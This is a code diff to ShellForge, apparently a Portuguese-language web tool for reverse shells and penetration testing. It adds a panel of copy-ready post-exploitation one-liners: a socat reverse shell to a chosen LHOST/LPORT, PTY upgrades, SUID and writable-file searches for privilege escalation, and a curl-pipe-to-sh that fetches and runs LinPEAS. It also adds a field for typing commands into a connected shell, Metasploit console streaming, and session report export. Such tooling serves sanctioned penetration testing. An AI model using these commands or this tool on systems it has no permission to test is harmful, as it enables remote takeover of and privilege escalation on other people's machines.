@@ -53,7 +53,12 @@
   // Remove sequências de escape ANSI do output de processos (nc, socat, etc.).
   function stripAnsi(str) {
     // eslint-disable-next-line no-control-regex
-    return str.replace(/\x1b\[[0-9;]*[a-zA-Z]/g, '').replace(/\x1b[()][A-Z0-9]/g, '');
+    return str
+      .replace(/\x1b\[[0-9;]*[a-zA-Z]/g, '')    // CSI (ESC[) — cores, cursors
+      .replace(/\x1b\][^\x07\x1b]*(?:\x07|\x1b\\)/g, '') // OSC (ESC]) — set title, hyperlinks
+      .replace(/\x1bP[^\x1b]*\x1b\\/g, '')       // DCS (ESC P) — device control
+      .replace(/\x1b_[^\x1b]*\x1b\\/g, '')       // APC (ESC _) — private
+      .replace(/\x1b[()][A-Z0-9]/g, '');         // character set designation
   }
 
   async function copyClip(text) {
@@ -410,6 +415,98 @@
       </div>`;
   }
 
+  // ── ShellUpgradePanel ─────────────────────────────────────────────
+
+  const UPGRADE_STEPS = [
+    {
+      label: 'python3 pty',
+      cmd: "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+      hint: 'Spawna bash com pty via Python 3'
+    },
+    {
+      label: 'python2 pty',
+      cmd: "python -c 'import pty; pty.spawn(\"/bin/bash\")'",
+      hint: 'Idem com Python 2'
+    },
+    {
+      label: 'script /dev/null',
+      cmd: 'script /dev/null -c bash',
+      hint: 'Alternativa sem Python — usa script(1)'
+    },
+    {
+      label: 'socat pty',
+      cmd: 'socat exec:\'bash -li\',pty,stderr,setsid,sigint,sane tcp:{LHOST}:{LPORT}',
+      hint: 'Reverse shell com pty completo via socat (preencha LHOST/LPORT)'
+    },
+    {
+      label: 'stty raw + fg',
+      cmd: '# No terminal LOCAL (atacante):\nCtrl+Z\nstty raw -echo; fg\nreset\nexport TERM=xterm SHELL=bash',
+      hint: 'Após obter pty: suspende nc, ajusta stty local e retoma'
+    },
+    {
+      label: 'fix COLUMNS/ROWS',
+      cmd: 'stty rows 50 columns 220',
+      hint: 'Ajusta dimensões do terminal após upgrade (use: stty size no local)'
+    },
+    {
+      label: 'buscar SUID',
+      cmd: 'find / -perm -4000 -type f 2>/dev/null',
+      hint: 'Lista binários SUID para privesc'
+    },
+    {
+      label: 'buscar writable',
+      cmd: 'find / -writable -not -path "/proc/*" -not -path "/sys/*" 2>/dev/null',
+      hint: 'Arquivos graváveis no sistema'
+    },
+    {
+      label: 'LinPEAS (curl)',
+      cmd: 'curl -sL https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh',
+      hint: 'Baixa e executa LinPEAS para enumeração automática'
+    },
+    {
+      label: 'whoami + id',
+      cmd: 'whoami && id && hostname && uname -a',
+      hint: 'Informações rápidas sobre o usuário e sistema'
+    }
+  ];
+
+  function ShellUpgradePanel() {
+    const [copied, setCopied] = useState(null);
+
+    function doCopy(idx, cmd) {
+      copy(cmd, UPGRADE_STEPS[idx].label);
+      setCopied(idx);
+      setTimeout(() => setCopied(c => c === idx ? null : c), 1000);
+    }
+
+    return html`
+      <div class="panel">
+        <h2>5. Upgrade de shell & pós-exploração</h2>
+        <div class="hint u-mb10">
+          One-liners prontos para transformar uma shell dumb em pty interativo e iniciar enumeração.
+        </div>
+        <div class="table-wrap">
+          <table>
+            <thead><tr>
+              <th class="u-w120">Ação</th>
+              <th>Comando</th>
+              <th class="u-w56"></th>
+            </tr></thead>
+            <tbody>
+              ${UPGRADE_STEPS.map((s, i) => html`
+                <tr key=${i}>
+                  <td class="u-fs-sm"><strong>${s.label}</strong><br/>
+                    <span class="u-opacity-7 u-fs-xs">${s.hint}</span></td>
+                  <td class="cmd-cell" title="Clique para copiar" onClick=${() => doCopy(i, s.cmd)}>${s.cmd}</td>
+                  <td><button class=${'copy-btn' + (copied === i ? ' copied' : '')}
+                    onClick=${() => doCopy(i, s.cmd)}>${copied === i ? 'ok' : 'copiar'}</button></td>
+                </tr>`)}
+            </tbody>
+          </table>
+        </div>
+      </div>`;
+  }
+
   // ── AutoListenerPanel ──────────────────────────────────────────────
 
   function AutoListenerPanel({ defaultPort }) {
@@ -419,6 +516,8 @@
     const [output, setOutput] = useState('');
     const [status, setStatus] = useState('');
     const [notifyEnabled, setNotifyEnabled] = useState(false);
+    const [cmdInput, setCmdInput] = useState('');
+    const [stdinAvail, setStdinAvail] = useState(false);
     const sseRef = useRef(null);
     const outRef = useRef(null);
     const prevLinesRef = useRef(0);
@@ -449,7 +548,7 @@
     async function start() {
       const p = parseInt(lport, 10);
       if (!p || p < 1 || p > 65535) { toast('porta inválida'); return; }
-      setOutput(''); setStatus('iniciando...'); prevLinesRef.current = 0;
+      setOutput(''); setStatus('iniciando...'); prevLinesRef.current = 0; setStdinAvail(false);
       try {
         const r = await apiPost('/api/listener/start', { port: p, type: ltype });
         setRunning(true);
@@ -458,9 +557,17 @@
         const sse = new EventSource(`/api/listener/events/${p}`);
         sseRef.current = sse;
         sse.addEventListener('data', ev => {
-          try { appendLine(stripAnsi(JSON.parse(ev.data).line)); } catch (_) {}
+          try {
+            const line = stripAnsi(JSON.parse(ev.data).line);
+            appendLine(line);
+            // stdin disponível se recebemos qualquer output (shell conectou)
+            setStdinAvail(true);
+          } catch (_) {}
         });
-        const done = () => { setRunning(false); setStatus('■ listener encerrado'); sse.close(); sseRef.current = null; };
+        const done = () => {
+          setRunning(false); setStdinAvail(false);
+          setStatus('■ listener encerrado'); sse.close(); sseRef.current = null;
+        };
         sse.addEventListener('close', done);
         sse.addEventListener('error', done);
       } catch (e) { setStatus(`✗ ${e.message}`); }
@@ -469,15 +576,28 @@
     async function stop() {
       const p = parseInt(lport, 10);
       try { await apiPost('/api/listener/stop', { port: p }); } catch (_) {}
-      setRunning(false); setStatus('■ listener encerrado');
+      setRunning(false); setStdinAvail(false); setStatus('■ listener encerrado');
       if (sseRef.current) { sseRef.current.close(); sseRef.current = null; }
+    }
+
+    async function sendStdin() {
+      if (!cmdInput || !running) return;
+      const p = parseInt(lport, 10);
+      const data = cmdInput + '\n';
+      setCmdInput('');
+      try {
+        await apiPost('/api/listener/write', { port: p, data });
+      } catch (e) {
+        toast(`stdin: ${e.message}`);
+      }
     }
 
     return html`
       <div class="panel">
-        <h2>5. Listener automático</h2>
+        <h2>6. Listener automático</h2>
         <div class="hint u-mb10">
           Inicia nc/ncat/socat/pwncat localmente via servidor HTTP (apenas 127.0.0.1).
+          Quando uma shell conectar, o campo abaixo do output permite enviar comandos diretamente.
         </div>
         <div class="grid u-mb10">
           <div>
@@ -503,8 +623,19 @@
         </div>
         <div class="hint u-mb6">${status}</div>
         ${running || output ? html`
-          <div class="table-wrap u-scroll-200" ref=${outRef}>
+          <div class=${'table-wrap u-scroll-200 listener-output-wrap' + (stdinAvail ? ' connected' : '')}
+            ref=${outRef}>
+            ${stdinAvail ? html`<div class="listener-connected-badge u-mb4">● SHELL CONECTADO</div>` : null}
             <pre class="u-pre-out">${output}</pre>
+          </div>
+          <div class="u-flex u-gap6 u-mt6">
+            <input id="listener-cmd-input" type="text" value=${cmdInput} class="u-flex1"
+              autocomplete="off"
+              placeholder=${stdinAvail ? 'comando → Enter para enviar  |  Ctrl+K foca aqui' : 'aguardando conexão...'}
+              disabled=${!running}
+              onInput=${e => setCmdInput(e.target.value)}
+              onKeyDown=${e => { if (e.key === 'Enter') sendStdin(); }} />
+            <button class="copy-btn" onClick=${sendStdin} disabled=${!running}>enviar</button>
           </div>` : null}
       </div>`;
   }
@@ -555,7 +686,7 @@
 
     return html`
       <div class="panel">
-        <h2>6. msfvenom (geração real de payload)</h2>
+        <h2>7. msfvenom (geração real de payload)</h2>
         <div class="hint u-hint-top">Chama msfvenom localmente via API. Requer Metasploit instalado.</div>
         <div class="grid u-mb10">
           <div>
@@ -703,21 +834,25 @@
     const [output, setOutput] = useState('');
     const [prompt, setPrompt] = useState('');
     const [input, setInput] = useState('');
-    const pollRef = useRef(null);
+    const sseRef = useRef(null);
     const outRef = useRef(null);
 
-    function startPoll(id) {
-      clearInterval(pollRef.current);
-      pollRef.current = setInterval(async () => {
+    function startSse(id) {
+      if (sseRef.current) { sseRef.current.close(); sseRef.current = null; }
+      if (!id) return;
+      const sse = new EventSource(`/api/msf/console/events/${id}`);
+      sseRef.current = sse;
+      sse.addEventListener('data', ev => {
         try {
-          const r = await apiPost('/api/msf/console/read', { id });
+          const r = JSON.parse(ev.data);
           if (r.data) {
             setOutput(o => o + r.data);
             setTimeout(() => { if (outRef.current) outRef.current.scrollTop = outRef.current.scrollHeight; }, 10);
           }
-          setPrompt(r.prompt || '');
+          if (r.prompt !== undefined) setPrompt(r.prompt);
         } catch (_) {}
-      }, 500);
+      });
+      sse.onerror = () => {};
     }
 
     async function newConsole() {
@@ -725,18 +860,20 @@
         const { id } = await apiPost('/api/msf/console/create', {});
         setConsoles(prev => [...prev, id]);
         setSelId(id); setOutput('');
-        startPoll(id);
+        startSse(id);
         toast(`console #${id} criado`);
       } catch (e) { toast(`✗ ${e.message}`); }
     }
 
     async function destroyConsole() {
       if (!selId) return;
+      if (sseRef.current) { sseRef.current.close(); sseRef.current = null; }
       try { await apiPost('/api/msf/console/destroy', { id: selId }); } catch (_) {}
-      clearInterval(pollRef.current);
       setConsoles(prev => {
         const l = prev.filter(c => c !== selId);
-        setSelId(l[0] || '');
+        const next = l[0] || '';
+        setSelId(next);
+        startSse(next);
         return l;
       });
       setOutput('');
@@ -744,8 +881,7 @@
 
     function switchConsole(id) {
       setSelId(id); setOutput('');
-      clearInterval(pollRef.current);
-      if (id) startPoll(id);
+      startSse(id);
     }
 
     async function send() {
@@ -755,7 +891,7 @@
       catch (e) { toast(`✗ ${e.message}`); }
     }
 
-    useEffect(() => () => clearInterval(pollRef.current), []);
+    useEffect(() => () => { if (sseRef.current) sseRef.current.close(); }, []);
 
     return html`
       <div>
@@ -957,7 +1093,7 @@
 
     return html`
       <div class="panel">
-        <h2>7. Metasploit RPC</h2>
+        <h2>8. Metasploit RPC</h2>
         <div class="hint u-hint-top">
           Conecta ao msfrpcd local ou remoto.
           Inicie com: <code>msfrpcd -P senha -S false</code> (sem SSL) ou <code>msfrpcd -P senha</code> (SSL).
@@ -994,16 +1130,102 @@
       </div>`;
   }
 
+  // ── ExportPanel ────────────────────────────────────────────────────
+
+  function ExportPanel({ ip, port, shell, encoding, history }) {
+    const [fmt, setFmt] = useState('md');
+
+    function buildMarkdown() {
+      const ts = new Date().toISOString();
+      const lines = [
+        '# ShellForge — Relatório de Sessão',
+        '',
+        `**Data:** ${ts}`,
+        `**LHOST:** ${ip}  **LPORT:** ${port}  **Shell:** ${shell}  **Encoding:** ${encoding}`,
+        '',
+        '---',
+        '',
+        '## Payloads utilizados',
+        '',
+        '| Hora | Ação | Nome | Comando |',
+        '|------|------|------|---------|'
+      ];
+      history.forEach(e => {
+        const d = new Date(e.ts);
+        const t = `${String(d.getHours()).padStart(2,'0')}:${String(d.getMinutes()).padStart(2,'0')}:${String(d.getSeconds()).padStart(2,'0')}`;
+        lines.push(`| ${t} | ${e.action} | ${e.name} | \`${e.cmd.replace(/`/g, "'")}\` |`);
+      });
+      return lines.join('\n') + '\n';
+    }
+
+    function buildHtml() {
+      const md = buildMarkdown();
+      const rows = history.map(e => {
+        const d = new Date(e.ts);
+        const t = `${String(d.getHours()).padStart(2,'0')}:${String(d.getMinutes()).padStart(2,'0')}:${String(d.getSeconds()).padStart(2,'0')}`;
+        return `<tr><td>${t}</td><td><code>${e.action}</code></td><td>${e.name}</td><td><code>${e.cmd.replace(/</g,'&lt;').replace(/>/g,'&gt;')}</code></td></tr>`;
+      }).join('\n');
+      return `<!DOCTYPE html>
+<html lang="pt">
+<head><meta charset="utf-8"><title>ShellForge Report</title>
+<style>body{font-family:monospace;background:#1a1a1a;color:#ccc;padding:2rem}
+table{border-collapse:collapse;width:100%}th,td{border:1px solid #444;padding:6px 10px;text-align:left}
+th{background:#333}code{color:#0f0}h1{color:#0f0}</style>
+</head><body>
+<h1>ShellForge — Relatório de Sessão</h1>
+<p><strong>Data:</strong> ${new Date().toISOString()}<br>
+<strong>LHOST:</strong> ${ip} &nbsp;<strong>LPORT:</strong> ${port} &nbsp;<strong>Shell:</strong> ${shell} &nbsp;<strong>Encoding:</strong> ${encoding}</p>
+<hr>
+<h2>Payloads utilizados</h2>
+<table><thead><tr><th>Hora</th><th>Ação</th><th>Nome</th><th>Comando</th></tr></thead>
+<tbody>${rows}</tbody></table>
+</body></html>`;
+    }
+
+    function doExport() {
+      if (!history.length) { toast('histórico vazio — copie ou baixe payloads primeiro'); return; }
+      if (fmt === 'md') {
+        triggerDl(`shellforge-report-${Date.now()}.md`, buildMarkdown(), 'text/markdown;charset=utf-8');
+      } else {
+        triggerDl(`shellforge-report-${Date.now()}.html`, buildHtml(), 'text/html;charset=utf-8');
+      }
+      toast('relatório exportado');
+    }
+
+    if (!history.length) return null;
+
+    return html`
+      <div class="panel">
+        <h2>Exportar sessão</h2>
+        <div class="hint u-mb10">
+          Gera um relatório com os payloads copiados/baixados nesta sessão — útil como evidência de pentest.
+        </div>
+        <div class="u-flex u-gap6 u-flex-av">
+          <label>Formato</label>
+          <select value=${fmt} onChange=${e => setFmt(e.target.value)}>
+            <option value="md">Markdown (.md)</option>
+            <option value="html">HTML (.html)</option>
+          </select>
+          <button class="copy-btn" onClick=${doExport}>⬇ exportar relatório</button>
+          <span class="count-pill">${history.length} entrada(s)</span>
+        </div>
+      </div>`;
+  }
+
   // ── HistoryPanel ────────────────────────────────────────────────────
 
-  function HistoryPanel() {
-    // U5: histórico persistido em localStorage
-    const [history, setHistory] = useLS('shellforge.history', []);
+  function HistoryPanel({ history, setHistory }) {
     const [open, setOpen] = useState(false);
+    const [search, setSearch] = useState('');
 
     useEffect(() => { _historySetFn = setHistory; return () => { _historySetFn = () => {}; }; }, [setHistory]);
 
     if (!history.length) return null;
+
+    const q = search.toLowerCase();
+    const filtered = q
+      ? history.filter(e => (e.name + ' ' + e.cmd).toLowerCase().includes(q))
+      : history;
 
     function fmt(ts) {
       const d = new Date(ts);
@@ -1014,9 +1236,12 @@
       <div class="panel">
         <h2 class="u-history-header" onClick=${() => setOpen(o => !o)}>
           ${open ? '▾' : '▸'} Histórico da sessão
-          <span class="count-pill u-ml8">${history.length}</span>
+          <span class="count-pill u-ml8">${filtered.length}/${history.length}</span>
         </h2>
         ${open ? html`
+          <input type="text" class="u-history-search" value=${search}
+            placeholder="Filtrar histórico por nome ou comando..."
+            onInput=${e => setSearch(e.target.value)} />
           <div class="table-wrap u-scroll-220">
             <table>
               <thead><tr>
@@ -1027,7 +1252,9 @@
                 <th class="u-w60"></th>
               </tr></thead>
               <tbody>
-                ${history.map((e, i) => html`
+                ${filtered.length === 0
+                  ? html`<tr><td colspan="5" class="u-opacity-5">nenhum resultado</td></tr>`
+                  : filtered.map((e, i) => html`
                   <tr key=${i}>
                     <td class="u-fs-xs u-opacity-7">${fmt(e.ts)}</td>
                     <td><span class="meta-tag">${e.action}</span></td>
@@ -1066,6 +1293,8 @@
       });
     }
 
+    const [history, setHistory] = useLS('shellforge.history', []);
+
     const [data, setData] = useState(null);
     const [search, setSearch] = useState('');
     const [activeOs, setOs] = useState(null);
@@ -1092,6 +1321,12 @@
           ev.preventDefault();
           const el = document.getElementById('search-input');
           if (el) el.focus();
+        }
+        // Ctrl+K: foca o input do terminal interativo do listener
+        if (ev.key === 'k' && ev.ctrlKey && !typing) {
+          ev.preventDefault();
+          const el = document.getElementById('listener-cmd-input');
+          if (el) { el.focus(); el.scrollIntoView({ behavior: 'smooth', block: 'center' }); }
         }
         if (ev.key === 'Escape' && document.activeElement && document.activeElement.id === 'search-input') {
           setSearch(''); document.activeElement.blur();
@@ -1191,10 +1426,12 @@
             selectedIdx=${listenerIdx} setSelectedIdx=${setListenerIdx}
             panelRef=${listenerRef} />
 
+          <${ShellUpgradePanel} />
           <${AutoListenerPanel} defaultPort=${port} />
           <${MsfvenomPanel} defaultIp=${ip} defaultPort=${port} />
           <${MsfRpcPanel} />
-          <${HistoryPanel} />
+          <${ExportPanel} ip=${ip} port=${port} shell=${shell} encoding=${encoding} history=${history} />
+          <${HistoryPanel} history=${history} setHistory=${setHistory} />
         </div>
       </div>
       <${Toast} />`;
